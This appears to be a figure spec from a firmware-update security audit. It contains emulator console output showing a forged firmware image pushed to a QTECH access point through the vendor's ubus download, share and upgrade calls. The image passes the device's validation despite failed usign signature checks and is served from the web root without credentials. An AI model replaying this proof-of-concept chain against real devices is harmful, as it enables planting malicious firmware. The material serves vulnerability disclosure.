@@ -1,0 +1,23 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/QTECH/QWP-86__B16-12/image/5_emulation.png",
+ "code": "(serial console of the emulated AP; forged image = rebuilt rootfs with vendor trailer replayed, CRC32 recomputed)\n## 4. control: original vendor image\n/usr/libexec/validate_firmware_image /tmp/vendor.bin\n{\n\t\"tests\": {\n\t\"valid\": true,\n\t\"forceable\": true,\n\t\"allow_backup\": true\n}\nexit=0\n## 5. controller message -> vendor download path (forged image served by a stand-in controller on 127.0.0.1:8080)\n-- ubus call wimark.firmware2 download {\"url\":\"http://127.0.0.1:8080/poc-forged.bin\",\"available_md5\":\"00000000000000000000000000000000\"}\n{\n\t\"state\": \"DOWNLOADING\",\n\t\"current_md5\": \"\",\n\t\"available_md5\": \"\"\n}\ndownload exit=0\n-- ubus call wimark.firmware2 status\n{\n\t\"state\": \"IDLE\",\n\t\"current_md5\": \"\",\n\t\"available_md5\": \"7d6504fa69167cfee77b756504e253e9\"\n}\nMon Dec 28 16:25:10 2026 daemon.info selfupgrade2[1862]: Upgrade image download is complete\nMon Dec 28 16:25:10 2026 daemon.info selfupgrade2[1862]: Hashes do not match: expected '00000000000000000000000000000000', got '7d6504fa69167cfee77b756504e253e9'\n-rw-r--r--    1 root     root      16128824 Dec 28 16:25 /tmp/fw_selfupgrade.bin\n7d6504fa69167cfee77b756504e253e9  /tmp/fw_selfupgrade.bin\n\n## 6. share(): pending image linked into the web root\n-- ubus call wimark.firmware2 share\n{\n\t\"state\": \"SHARING\",\n\t\"current_md5\": \"\",\n\t\"available_md5\": \"7d6504fa69167cfee77b756504e253e9\"\n}\nshare exit=0\nlrwxrwxrwx    1 root     root            23 Dec 28 16:25 /www/fw_selfupgrade.bin -> /tmp/fw_selfupgrade.bin\n$ curl http://127.0.0.1:59001/fw_selfupgrade.bin   # no cookie, no credentials\nHTTP/1.1 200 OK\nContent-Length: 16128824\nhttp_code=200 bytes=16128824\ndownloaded md5=7d6504fa69167cfee77b756504e253e9 forged md5=7d6504fa69167cfee77b756504e253e9 identical=True\n## 7. device-side validation of the downloaded forged image\n-- /usr/libexec/validate_firmware_image /tmp/fw_selfupgrade.bin\nverifying sysupgrade tar file integrity\n{\n\t\"tests\": {\n\t\t\"fwtool_signature\": true,\n\t\t\"fwtool_device_match\": true\n\t},\n\t\"valid\": true,\n\t\"forceable\": true,\n\t\"allow_backup\": true\n}\nexit=0\n-- sysupgrade --test /tmp/fw_selfupgrade.bin\nverifying sysupgrade tar file integrity\nsysupgrade --test exit=0\n\n## 8. what a working check (fwtool.sh:21-22) would say: vendor usign vs. image payload\nusign signatures found in trailer: 2\n-- usign -V -p /etc/opkg/keys/491b8c6abaa45e5b -x /tmp/cert1.sig -m /tmp/payload.bin   (/tmp/vendor.bin)\nverification failed\nusign exit=1\n-- usign -V -p /etc/opkg/keys/491b8c6abaa45e5b -x /tmp/cert2.sig -m /tmp/payload.bin   (/tmp/vendor.bin)\nOK\nusign exit=0\nusign signatures found in trailer: 2\n-- usign -V -p /etc/opkg/keys/491b8c6abaa45e5b -x /tmp/cert1.sig -m /tmp/payload.bin   (/tmp/fw_selfupgrade.bin)\nverification failed\nusign exit=1\n-- usign -V -p /etc/opkg/keys/491b8c6abaa45e5b -x /tmp/cert2.sig -m /tmp/payload.bin   (/tmp/fw_selfupgrade.bin)\nverification failed\nusign exit=1\n\n## 9. upgrade through the vendor entry point, force_upgrade=false\n-- ubus call wimark.firmware2 upgrade {\"force_upgrade\":false}\n{\n\t\"state\": \"UPGRADING\",\n\t\"current_md5\": \"7d6504fa69167cfee77b756504e253e9\",\n\t\"available_md5\": \"7d6504fa69167cfee77b756504e253e9\"\n}\nupgrade exit=0\nMon Dec 28 16:26:26 MSK 2026 upgrade: Sending TERM to remaining processes ...\nMon Dec 28 16:26:27 MSK 2026 upgrade: Sending signal TERM to sh (3458)\nMon Dec 28 16:26:27 MSK 2026 upgrade: Sending signal TERM to bridge (3471)\nMon Dec 28 16:26:28 MSK 2026 upgrade: Sending signal TERM to uhttpd (4239)\nMon Dec 28 16:26:28 MSK 2026 upgrade: Sending signal TERM to S95done (4646)\nMon Dec 28 16:26:28 MSK 2026 upgrade: Sending signal TERM to sh (4671)\nMon Dec 28 16:26:28 MSK 2026 upgrade: Sending signal TERM to sleep (4673)\nMon Dec 28 16:26:33 MSK 2026 upgrade: Sending KILL to remaining processes ...\nMon Dec 28 16:26:41 MSK 2026 upgrade: Switching to ramdisk...\nMon Dec 28 13:26:53 UTC 2026 upgrade: Performing system upgrade...\nverifying sysupgrade tar file integrity\ncannot find ubi mtd partition rootfs\nsysupgrade failed\n",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  6,
+  26,
+  28,
+  42,
+  43,
+  52,
+  59,
+  64,
+  67,
+  71,
+  74,
+  84,
+  94,
+  96
+ ],
+ "title": "QEMU full-system run \u2014 attacker-built image through wimark.firmware2 download/share/upgrade and the device-side validation gate"
+}
